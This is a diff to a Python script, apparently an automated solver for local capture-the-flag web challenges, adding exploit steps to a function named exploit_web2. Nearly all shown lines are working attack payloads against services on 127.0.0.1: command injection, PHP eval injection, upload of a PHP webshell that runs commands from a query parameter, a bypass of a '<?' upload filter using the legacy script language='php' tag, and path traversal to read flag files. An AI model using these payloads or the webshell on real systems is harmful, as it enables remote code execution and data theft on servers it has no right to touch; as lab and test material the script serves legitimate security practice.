@@ -238,6 +238,24 @@ def exploit_web2():
     r = requests.post("http://127.0.0.1:5003/", data={"host": "127.0.0.1; cat /flag.txt"})
     got["p_cmdi"] = _find_flag(r.text)
 
+    # p_php_eval : injection de code PHP via eval() (simulé).
+    got["p_php_eval"] = _find_flag(
+        requests.get("http://127.0.0.1:5022/", params={"expr": "system('cat /flag.txt')"}).text
+    )
+
+    # p_php_upload : upload d'un webshell PHP (simulé) puis exécution.
+    requests.post("http://127.0.0.1:5023/", files={"f": ("shell.php", "<?php system($_GET['c']); ?>")})
+    got["p_php_upload"] = _find_flag(
+        requests.get("http://127.0.0.1:5023/uploads/shell.php", params={"c": "cat /flag.txt"}).text
+    )
+
+    # p_php_filter : filtre "<?" contourné par la balise héritée <script language="php">.
+    requests.post(
+        "http://127.0.0.1:5024/",
+        files={"f": ("bypass.php", '<script language="php">system("cat /flag.txt");</script>')},
+    )
+    got["p_php_filter"] = _find_flag(requests.get("http://127.0.0.1:5024/uploads/bypass.php").text)
+
     # p_lfi : traversal classique.
     got["p_lfi"] = _find_flag(requests.get("http://127.0.0.1:5004/", params={"page": "../secret/flag.txt"}).text)
 
